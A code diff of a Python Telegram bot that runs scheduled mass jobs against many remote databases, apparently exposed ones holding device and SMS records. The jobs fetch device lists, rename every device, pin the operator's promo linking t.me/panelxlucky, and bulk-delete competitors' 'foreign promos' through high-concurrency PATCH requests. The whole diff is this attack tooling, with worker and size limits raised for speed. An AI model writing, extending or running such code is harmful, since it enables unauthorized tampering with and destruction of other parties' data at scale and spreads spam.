     pats_lower = [p.strip().lower() for p in pattern.splitlines() if p.strip()]
     fast_bytes = list({
@@ -2224,13 +2084,17 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
         *[kw.encode("utf-8") for kw in _SPAM_KEYWORDS],
         *[p.encode("utf-8") for p in pats_lower],
     })
-    active_urls = urls
-    total_urls = len(active_urls)
+    total_urls = len(urls)
+    if not total_urls:
+        return 0
     done = 0
     total_deleted = 0
     lock = threading.Lock()
-    NUM_CLUSTERS = min(2, max(1, total_urls))
-    WORKERS_PER_CLUSTER = 120
+    num_clusters = min(CPU_CORES, max(1, total_urls))
+    workers_per_cluster = 160
+
+    def _is_stopped():
+        return bool(_sched_runtime["stop"] or (stop_fn and stop_fn()))
 
     async def _run_del_cluster(sub_urls: list):
         nonlocal done, total_deleted
@@ -2239,18 +2103,19 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
             queue.put_nowait(u)
 
         connector = aiohttp.TCPConnector(
-            limit=_cluster_limit(400, NUM_CLUSTERS),
+            limit=_cluster_limit(450, num_clusters),
             resolver=_CachedResolver(),
             enable_cleanup_closed=True, family=socket.AF_INET,
             force_close=False,
-            ttl_dns_cache=3600
+            ttl_dns_cache=3600,
+            keepalive_timeout=30
         )
 
         async with aiohttp.ClientSession(connector=connector) as session:
             async def _worker():
                 nonlocal done, total_deleted
                 while True:
-                    if _sched_runtime["stop"]:
+                    if _is_stopped():
                         return
                     try:
                         base_url = queue.get_nowait()
@@ -2259,16 +2124,16 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
 
                     db_del = 0
                     try:
-                        # Fast-Path: 1 GET /messages.json + 1 PATCH /messages.json?print=silent per DB (capped at 4MB for fast bandwidth)
+                        # Fast-Path: 1 GET /messages.json + 1 PATCH /messages.json?print=silent per DB (16MB cap for 8GB RAM)
                         fast_ok = False
                         try:
                             async with session.get(
                                 f"{base_url}/messages.json",
-                                timeout=aiohttp.ClientTimeout(total=10, sock_connect=3, sock_read=7)
+                                timeout=aiohttp.ClientTimeout(total=12, sock_connect=3, sock_read=9)
                             ) as r:
                                 if r.status == 200:
-                                    raw = await r.content.read(4_194_305)
-                                    if len(raw) > 4_194_304:
+                                    raw = await r.content.read(16_777_217)
+                                    if len(raw) > 16_777_216:
                                         del raw
                                         raise ValueError("too_large")
                                     fast_ok = True
@@ -2300,7 +2165,7 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
                                                 if db_patch:
                                                     patch_keys = list(db_patch.keys())
                                                     for pi in range(0, len(patch_keys), 1000):
-                                                        if _sched_runtime["stop"]:
+                                                        if _is_stopped():
                                                             break
                                                         sub_patch = {k: None for k in patch_keys[pi:pi + 1000]}
                                                         cnt = len(sub_patch)
@@ -2341,11 +2206,11 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
                         except (ValueError, asyncio.TimeoutError):
                             fast_ok = False
                         except aiohttp.ClientConnectorError:
-                            fast_ok = True  # Unreachable host
+                            fast_ok = True
                         except Exception:
                             fast_ok = False
 
-                        if not fast_ok:
+                        if not fast_ok and not _is_stopped():
                             devs = []
                             try:
                                 async with session.get(
@@ -2363,10 +2228,10 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
                                 devs = []
 
                             if devs:
-                                dev_sem = asyncio.Semaphore(40)
+                                dev_sem = asyncio.Semaphore(50)
 
                                 async def _scan_and_purge_dev(dev_id):
-                                    if _sched_runtime["stop"]:
+                                    if _is_stopped():
                                         return 0
                                     async with dev_sem:
                                         try:
@@ -2434,9 +2299,9 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
                                         except Exception:
                                             return 0
 
-                                CHUNK = 150
+                                CHUNK = 200
                                 for i in range(0, len(devs), CHUNK):
-                                    if _sched_runtime["stop"]:
+                                    if _is_stopped():
                                         break
                                     res = await asyncio.gather(
                                         *(_scan_and_purge_dev(d) for d in devs[i:i + CHUNK]),
@@ -2453,80 +2318,49 @@ async def _sched_inline_delete(urls: list, pattern: str) -> int:
                         done += 1
                         total_deleted += db_del
                         _sched_runtime["progress"] = f"{done}/{total_urls} DBs | Deleted: {total_deleted:,}"
-                        need_gc = (done % 1000 == 0)
-                    if need_gc:
-                        gc.collect()
+                        if progress_cb:
+                            progress_cb(done, total_urls, total_deleted)
 
-            workers = [asyncio.create_task(_worker()) for _ in range(min(WORKERS_PER_CLUSTER, len(sub_urls) or 1))]
-
-            async def _stop_watcher():
-                while not all(w.done() for w in workers):
-                    if _sched_runtime["stop"]:
-                        for w in workers:
-                            if not w.done():
-                                w.cancel()
-                        return
-                    await asyncio.sleep(0.2)
-
-            watcher = asyncio.create_task(_stop_watcher())
+            workers = [asyncio.create_task(_worker()) for _ in range(min(workers_per_cluster, len(sub_urls) or 1))]
             await asyncio.gather(*workers, return_exceptions=True)
-            watcher.cancel()
 
-    def _del_cluster_thread(sub_urls: list):
-        loop, dns_pool = _new_fast_loop(128)
-        try:
-            loop.run_until_complete(_run_del_cluster(sub_urls))
-        finally:
-            loop.close()
-            dns_pool.shutdown(wait=False)
-
-    slices = [active_urls[i::NUM_CLUSTERS] for i in range(NUM_CLUSTERS)]
-    threads = [threading.Thread(target=_del_cluster_thread, args=(s,), daemon=True) for s in slices if s]
-    for t in threads:
-        t.start()
-    for t in threads:
-        await asyncio.to_thread(t.join)
-
+    _run_in_clusters(urls, num_clusters, _run_del_cluster)
     gc.collect()
     return total_deleted
 
 def _direct_auto_delete_thread(cid: int, mid: int, urls: list):
     """
     Direct 1-Click Auto-Delete for Match & Delete button:
-    Scans & deletes foreign top/promo spam inline per DB (zero RAM accumulation),
-    updating stats every 3s, with no confirmation prompt.
+    Scans & deletes all foreign top/promo spam except ours across 4 CPU cores.
     """
     state = _get(cid)
     t0 = time.time()
-    stop_evt = threading.Event()
+    dprog = {"done": 0, "total": len(urls), "deleted": 0}
 
-    def _progress_poller():
-        first = True
-        while not stop_evt.is_set():
-            stop_evt.wait(0.5 if first else 3.0)
-            first = False
-            if stop_evt.is_set() or (state and state.get("stop")):
-                break
-            prog = _sched_runtime.get("progress", "Scanning...")
-            txt = (
-                f"🗑️ <b>AUTO-CLEANING TOP SPAM...</b>\n"
-                f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                f"📊 <b>Progress:</b> <code>{prog}</code>\n"
-                f"🛡️ <b>Protected:</b> <code>t.me/panelxlucky</code> &amp; real SMS\n"
-                f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                f"⚡ <i>Inline delete active | Ultra-Fast 2GB Turbo Mode</i>"
-            )
-            edit_telegram_message(cid, mid, txt, reply_markup=stop_keyboard())
+    def _on_prog(done, tot, deleted):
+        dprog["done"] = done
+        dprog["total"] = tot
+        dprog["deleted"] = deleted
 
-    poller = threading.Thread(target=_progress_poller, daemon=True)
-    poller.start()
+    def _render():
+        return (
+            f"🗑️ <b>AUTO-CLEANING FOREIGN PROMOS...</b>\n"
+            f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"🌐 <b>DBs Scanned:</b> <code>{dprog['done']:,} / {dprog['total']:,}</code>\n"
+            f"🗑️ <b>Deleted:</b> <b><u>{dprog['deleted']:,}</u></b>\n"
+            f"🛡️ <b>Protected:</b> <code>t.me/panelxlucky</code> &amp; real SMS\n"
+            f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"⚡ <i>4-Core Inline Cleaner Active</i>"
+        )
 
-    loop, _dns_pool = _new_fast_loop(4)
+    stop_evt = _start_progress_poller(cid, mid, _render, lambda: state and state.get("stop"))
     total_deleted = 0
     try:
         _sched_runtime["stop"] = False
         _sched_runtime["progress"] = f"0/{len(urls)} DBs | Deleted: 0"
-        total_deleted = loop.run_until_complete(_sched_inline_delete(urls, ""))
+        total_deleted = _sched_inline_delete(
+            urls, "", stop_fn=lambda: state and state.get("stop"), progress_cb=_on_prog
+        )
     except Exception as e:
         stop_evt.set()
         edit_telegram_message(cid, mid, f"❌ <b>Delete Error:</b> {html.escape(str(e))}", reply_markup=main_menu_keyboard())
@@ -2534,8 +2368,6 @@ def _direct_auto_delete_thread(cid: int, mid: int, urls: list):
         return
     finally:
         stop_evt.set()
-        loop.close()
-        _dns_pool.shutdown(wait=False)
         _del(cid)
         gc.collect()
 
@@ -2567,59 +2399,82 @@ def _run_scheduler_job(notify_cid: int = None, status_mid: int = None):
     _sched_runtime["running"] = True
     _sched_runtime["stop"] = False
     _sched_runtime["started_at"] = time.time()
-    _sched_runtime["stage"] = "Stage 1/3: Scanning DBs"
+    _sched_runtime["stage"] = "Step 1/4: Fetching Devices in 1 Go"
     _sched_runtime["progress"] = f"0/{len(urls)} DBs"
-
-    stop_poll = threading.Event()
 
     t0 = time.time()
     total_devs = 0
-    ok_devs = 0
+    renamed_ok = 0
+    promo_ok = 0
     total_deleted = 0
     del_pat = cfg.get("delete_pattern", "").strip()
     stopped = False
 
-    loop, dns_pool = _new_fast_loop(4)
+    def _sched_stopped():
+        return bool(_sched_runtime["stop"])
+
     try:
-        # Stage 1: Fetch all devices
-        db_map = loop.run_until_complete(_sched_fetch_all(urls))
+        # Step 1: Fetch all devices in 1 go
+        db_map, _, _, _ = _engine_fetch_devices(
+            urls,
+            stop_fn=_sched_stopped,
+            progress_cb=lambda d, t, devs, e, err, dns: _sched_runtime.__setitem__(
+                "progress", dns if (dns and d == 0) else f"{d}/{t} DBs | {devs:,} devs"
+            )
+        )
         total_devs = sum(len(v) for v in db_map.values())
 
-        if _sched_runtime["stop"]:
+        # Step 2: Change device name
+        if _sched_stopped():
             stopped = True
         elif db_map:
-            # Stage 2: Combined Broadcast + Device Change (2x Speed)
-            _sched_runtime["stage"] = "Stage 2/3: Broadcast + Device Change"
+            _sched_runtime["stage"] = "Step 2/4: Changing Device Name"
             _sched_runtime["progress"] = f"0/{len(db_map)} DBs"
-            ok_devs, _ = loop.run_until_complete(
-                _sched_combined_blast_and_rename(
-                    db_map, cfg["device_name"], cfg["broadcast_msg"], cfg["sender_name"]
+            renamed_ok, _, _ = _engine_rename_devices(
+                db_map,
+                cfg["device_name"],
+                stop_fn=_sched_stopped,
+                progress_cb=lambda dbs_d, tot_dbs, ok_c, ret_c, tot_d: _sched_runtime.__setitem__(
+                    "progress", f"{dbs_d}/{tot_dbs} DBs | {ok_c:,}/{tot_d:,} devs"
                 )
             )
+
+        # Step 3: Add pinned promo message
+        if _sched_stopped():
+            stopped = True
+        elif db_map:
+            _sched_runtime["stage"] = "Step 3/4: Pinning Promo Message"
+            _sched_runtime["progress"] = f"0/{total_devs:,} devs"
+            promo_ok, _, _ = _engine_broadcast_promo(
+                db_map,
+                cfg["broadcast_msg"],
+                cfg["sender_name"],
+                stop_fn=_sched_stopped,
+                progress_cb=lambda ok_c, fail_c, tot_d: _sched_runtime.__setitem__(
+                    "progress", f"{ok_c:,}/{tot_d:,} devs"
+                )
+            )
+
         db_map.clear()
         del db_map
         gc.collect()
 
-        # Stage 3: Inline Top-Spam Auto-Cleaner + Optional Custom Patterns
-        if not _sched_runtime["stop"]:
-            _sched_runtime["stage"] = "Stage 3/3: Auto Top-Spam & Match Delete"
+        # Step 4: Delete all foreign shits & promos except ours
+        if not _sched_stopped():
+            _sched_runtime["stage"] = "Step 4/4: Deleting Foreign Promos"
             _sched_runtime["progress"] = f"0/{len(urls)} DBs"
-            total_deleted = loop.run_until_complete(_sched_inline_delete(urls, del_pat))
+            total_deleted = _sched_inline_delete(urls, del_pat, stop_fn=_sched_stopped)
 
-        if _sched_runtime["stop"]:
+        if _sched_stopped():
             stopped = True
     except Exception as e:
         print(f"[sched_job_err] {e}")
         if notify_cid:
             send_telegram_message(notify_cid, f"❌ <b>Scheduler Job Error:</b> {html.escape(str(e))}")
     finally:
-        stop_poll.set()
-        loop.close()
-        dns_pool.shutdown(wait=False)
         _sched_runtime["running"] = False
         _sched_runtime["stage"] = "Idle"
         _sched_runtime["progress"] = ""
-        gc.collect()
         gc.collect()
 
     # Record concise log in IST (keep last 5)
@@ -2628,9 +2483,9 @@ def _run_scheduler_job(notify_cid: int = None, status_mid: int = None):
     log_entry = {
         "ts": ist_now,
         "devices": total_devs,
-        "updated": ok_devs,
+        "renamed": renamed_ok,
+        "updated": promo_ok,
         "deleted": total_deleted,
-        "delete_skipped": (not bool(del_pat)),
         "status": "ABORTED" if stopped else "JOB SUCCESS",
         "secs": elapsed
     }
@@ -2642,18 +2497,15 @@ def _run_scheduler_job(notify_cid: int = None, status_mid: int = None):
 
     target_cid = notify_cid or cfg.get("owner_cid")
     if target_cid:
-        del_line = (
-            "deleted - skipped (no input)"
-            if log_entry["delete_skipped"]
-            else f"deleted - {total_deleted:,} messages"
-        )
         verdict = (
             f"⏰ <b>SCHEDULER RUN SUMMARY</b>\n"
-            f"<code>{del_line}</code>\n"
-            f"1. Scan DBs: ✅ ({total_devs:,} devs)\n"
-            f"2. Broadcast + Device Change: ✅ ({ok_devs:,})\n"
-            f"3. Match &amp; Delete: {'⏭️ Skipped' if log_entry['delete_skipped'] else '✅ Done'}\n"
-            f"🏁 <b>{log_entry['status']}</b> ({elapsed}s)"
+            f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"1. Fetch Devices: ✅ (<code>{total_devs:,}</code> devs)\n"
+            f"2. Device Change: ✅ (<code>{renamed_ok:,}</code>)\n"
+            f"3. Pin My Promo: ✅ (<code>{promo_ok:,}</code>)\n"
+            f"4. Clean Foreign Promos: ✅ (<code>{total_deleted:,}</code> deleted)\n"
+            f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+            f"🏁 <b>{log_entry['status']}</b> (<code>{elapsed}s</code>)"
         )
         send_telegram_message(target_cid, verdict, reply_markup=scheduler_menu_keyboard(cfg))
 
@@ -2967,48 +2819,6 @@ def on_user_message(message):
         )
         return
 
-    # 4c. Scheduler: Set Custom Hours
-    if step == "SCHED_CUSTOM_HOURS":
-        try:
-            hrs = float(text.strip())
-            if hrs <= 0 or hrs > 720:
-                raise ValueError("out of range")
-        except Exception:
-            send_telegram_message(cid, "⚠️ Send a valid number of hours (e.g., <code>0.5</code>, <code>4</code>, <code>12</code>):")
-            return
-
-        cfg = _load_sched_cfg()
-        cfg["interval_hours"] = hrs
-        cfg["owner_cid"] = cid
-        _save_sched_cfg(cfg)
-        if cfg.get("enabled"):
-            _sched_runtime["next_run"] = time.time() + hrs * 3600
-        _del(cid)
-        send_telegram_message(cid, _sched_menu_text(cfg), reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    # 4d. Scheduler: Set Pre-Assigned Delete Pattern (1 or more, newline-separated)
-    if step == "SCHED_SET_PATTERN":
-        lines = [p.strip() for p in text.splitlines() if p.strip()]
-        if not lines:
-            send_telegram_message(cid, "⚠️ Pattern cannot be empty. Send 1 or more text/links (one per line) to auto-delete:")
-            return
-
-        cfg = _load_sched_cfg()
-        cfg["delete_pattern"] = "\n".join(lines)
-        cfg["owner_cid"] = cid
-        _save_sched_cfg(cfg)
-        _del(cid)
-        preview = "\n".join(f"• <code>{html.escape(p[:50])}</code>" for p in lines[:5])
-        if len(lines) > 5:
-            preview += f"\n<i>...and {len(lines) - 5} more</i>"
-        send_telegram_message(
-            cid,
-            f"✅ <b>Auto-Delete Pattern(s) Saved ({len(lines)})!</b>\n{preview}\n\n" + _sched_menu_text(cfg),
-            reply_markup=scheduler_menu_keyboard(cfg)
-        )
-        return
-
     # 5. Broadcast Mode: Waiting for Message Text
     if step == "WAITING_MESSAGE":
         if not text:
@@ -3222,7 +3032,11 @@ def on_callback(call):
         edit_telegram_message(
             cid, mid,
             "⚡ <b>SCHEDULER JOB LAUNCHED!</b>\n"
-            "Running: Scan → Broadcast + Device Change → Auto Match &amp; Delete.\n"
+            "Running step-by-step:\n"
+            "1. Fetch Devices in 1 Go\n"
+            "2. Change Device Name\n"
+            "3. Pin My Promo\n"
+            "4. Clean Foreign Promos\n\n"
             "Tap <b>📊 Live Status</b> anytime to track progress.",
             reply_markup=scheduler_menu_keyboard(cfg)
         )
@@ -3314,160 +3128,10 @@ def on_callback(call):
         else:
             blocks = []
             for idx, lg in enumerate(logs, 1):
-                del_line = "deleted - skipped" if lg.get("delete_skipped") else f"deleted - {lg.get('deleted', 0):,} messages"
                 blocks.append(
                     f"<b>#{idx} [{lg.get('ts', '')}]</b>\n"
-                    f"<code>{del_line}</code>\n"
-                    f"Scan ({lg.get('devices', 0):,}) → Blast+Rename ({lg.get('updated', 0):,}) → Delete → <b>{lg.get('status', 'JOB SUCCESS')}</b>"
-                )
-            log_txt = "📜 <b>SCHEDULER LOGS (LAST 5)</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━\n" + "\n\n".join(blocks)
-        edit_telegram_message(cid, mid, log_txt, reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    # ── SCHEDULER: Menu & Automation Controls ──
-    if data == "sched_menu":
-        safe_answer_cb(call.id)
-        cfg = _load_sched_cfg()
-        if not cfg.get("owner_cid"):
-            cfg["owner_cid"] = cid
-            _save_sched_cfg(cfg)
-        edit_telegram_message(cid, mid, _sched_menu_text(cfg), reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    if data == "sched_start":
-        cfg = _load_sched_cfg()
-        cfg["enabled"] = True
-        cfg["owner_cid"] = cid
-        _save_sched_cfg(cfg)
-        hrs = float(cfg.get("interval_hours", 1.0))
-        _sched_runtime["next_run"] = time.time() + hrs * 3600
-        safe_answer_cb(call.id, f"▶️ Scheduler Started (Every {hrs}h)")
-        edit_telegram_message(cid, mid, _sched_menu_text(cfg), reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    if data == "sched_stop":
-        cfg = _load_sched_cfg()
-        cfg["enabled"] = False
-        _save_sched_cfg(cfg)
-        if _is_sched_running():
-            _sched_runtime["stop"] = True
-        _sched_runtime["next_run"] = 0.0
-        safe_answer_cb(call.id, "⏹️ Scheduler Stopped")
-        edit_telegram_message(cid, mid, _sched_menu_text(cfg), reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    if data == "sched_run_now":
-        if _is_sched_running():
-            safe_answer_cb(call.id, f"⚠️ Already running: {_sched_runtime['stage']}", show_alert=True)
-            return
-        if _active_count() >= MAX_CONCURRENT_JOBS:
-            safe_answer_cb(call.id, "⚠️ A manual job is currently active. Wait for it to finish.", show_alert=True)
-            return
-        cfg = _load_sched_cfg()
-        cfg["owner_cid"] = cid
-        _save_sched_cfg(cfg)
-        safe_answer_cb(call.id, "⚡ Launching Scheduler Job now...")
-        threading.Thread(target=_run_scheduler_job, args=(cid, mid), daemon=True).start()
-        edit_telegram_message(
-            cid, mid,
-            "⚡ <b>SCHEDULER JOB LAUNCHED!</b>\n"
-            "Running: Scan → Broadcast + Device Change → Auto Match &amp; Delete.\n"
-            "Tap <b>📊 Live Status</b> anytime to track progress.",
-            reply_markup=scheduler_menu_keyboard(cfg)
-        )
-        return
-
-    if data in ("sched_int_1", "sched_int_2", "sched_int_3"):
-        hrs = float(data.split("_")[-1])
-        cfg = _load_sched_cfg()
-        cfg["interval_hours"] = hrs
-        cfg["owner_cid"] = cid
-        _save_sched_cfg(cfg)
-        if cfg.get("enabled"):
-            _sched_runtime["next_run"] = time.time() + hrs * 3600
-        safe_answer_cb(call.id, f"⏱ Interval set to Every {int(hrs)}h")
-        edit_telegram_message(cid, mid, _sched_menu_text(cfg), reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    if data == "sched_int_custom":
-        safe_answer_cb(call.id)
-        _set(cid, _new_state(action="sched", step="SCHED_CUSTOM_HOURS"))
-        edit_telegram_message(
-            cid, mid,
-            "⏱ <b>CUSTOM SCHEDULER INTERVAL</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-            "Send the interval in <b>hours</b> (e.g., <code>1</code>, <code>4</code>, <code>6</code>, <code>12</code>, <code>24</code>):",
-            reply_markup=back_keyboard()
-        )
-        return
-
-    if data == "sched_set_pattern":
-        safe_answer_cb(call.id)
-        _set(cid, _new_state(action="sched", step="SCHED_SET_PATTERN"))
-        cfg = _load_sched_cfg()
-        cur = cfg.get("delete_pattern", "").strip()
-        cur_txt = f"\nCurrent: <code>{html.escape(cur[:50])}</code>" if cur else "\nCurrent: <i>None</i>"
-        edit_telegram_message(
-            cid, mid,
-            f"🗑️ <b>PRE-ASSIGN AUTO-DELETE PATTERNS</b>\n"
-            f"━━━━━━━━━━━━━━━━━━━━━━━━━━{cur_txt}\n\n"
-            f"Send <b>1 or more</b> text / URL / phrases (<b>one per line</b>) to automatically delete after every scheduled run:",
-            reply_markup=back_keyboard()
-        )
-        return
-
-    if data == "sched_clear_pattern":
-        cfg = _load_sched_cfg()
-        cfg["delete_pattern"] = ""
-        _save_sched_cfg(cfg)
-        safe_answer_cb(call.id, "🧹 Delete pattern cleared (will skip delete).")
-        edit_telegram_message(cid, mid, _sched_menu_text(cfg), reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    if data == "sched_status":
-        safe_answer_cb(call.id)
-        cfg = _load_sched_cfg()
-        enabled = cfg.get("enabled", False)
-        is_run = _is_sched_running()
-        next_in = ""
-        if enabled and not is_run and _sched_runtime["next_run"] > time.time():
-            rem = int(_sched_runtime["next_run"] - time.time())
-            next_in = f"\n⏳ <b>Next Run In:</b> <code>{rem // 3600}h {(rem % 3600) // 60}m {rem % 60}s</code>"
-        elif enabled and is_run:
-            elapsed = int(time.time() - _sched_runtime["started_at"])
-            next_in = f"\n⏱ <b>Elapsed:</b> <code>{elapsed}s</code>"
-
-        last_logs = cfg.get("logs", [])
-        last_line = f"\n🕒 <b>Last Run:</b> {last_logs[0]['ts']} — <b>{last_logs[0]['status']}</b>" if last_logs else "\n🕒 <b>Last Run:</b> <i>Never</i>"
-
-        st_txt = (
-            f"📊 <b>SCHEDULER LIVE STATUS</b>\n"
-            f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-            f"📡 <b>Schedule Enabled:</b> {'🟢 YES' if enabled else '🔴 NO'}\n"
-            f"⚙️ <b>Job Running Now:</b> {'⚡ YES' if is_run else '⚪ IDLE'}\n"
-            f"📍 <b>Current Stage:</b> <code>{_sched_runtime['stage']}</code>\n"
-            f"📈 <b>Stage Progress:</b> <code>{_sched_runtime['progress'] or 'N/A'}</code>"
-            f"{next_in}"
-            f"{last_line}\n"
-            f"━━━━━━━━━━━━━━━━━━━━━━━━━━"
-        )
-        edit_telegram_message(cid, mid, st_txt, reply_markup=scheduler_menu_keyboard(cfg))
-        return
-
-    if data == "sched_logs":
-        safe_answer_cb(call.id)
-        cfg = _load_sched_cfg()
-        logs = cfg.get("logs", [])[:5]
-        if not logs:
-            log_txt = "📜 <b>SCHEDULER LOGS (LAST 5)</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━\n<i>No automation runs recorded yet.</i>"
-        else:
-            blocks = []
-            for idx, lg in enumerate(logs, 1):
-                del_line = "deleted - skipped" if lg.get("delete_skipped") else f"deleted - {lg.get('deleted', 0):,} messages"
-                blocks.append(
-                    f"<b>#{idx} [{lg.get('ts', '')}]</b>\n"
-                    f"<code>{del_line}</code>\n"
-                    f"Scan ({lg.get('devices', 0):,}) → Blast+Rename ({lg.get('updated', 0):,}) → Delete → <b>{lg.get('status', 'JOB SUCCESS')}</b>"
+                    f"1.Fetch({lg.get('devices', 0):,}) → 2.Rename({lg.get('renamed', lg.get('updated', 0)):,}) → 3.Promo({lg.get('updated', 0):,}) → 4.Del({lg.get('deleted', 0):,})\n"
+                    f"<b>{lg.get('status', 'JOB SUCCESS')}</b> ({lg.get('secs', 0)}s)"
                 )
             log_txt = "📜 <b>SCHEDULER LOGS (LAST 5)</b>\n━━━━━━━━━━━━━━━━━━━━━━━━━━\n" + "\n\n".join(blocks)
         edit_telegram_message(cid, mid, log_txt, reply_markup=scheduler_menu_keyboard(cfg))
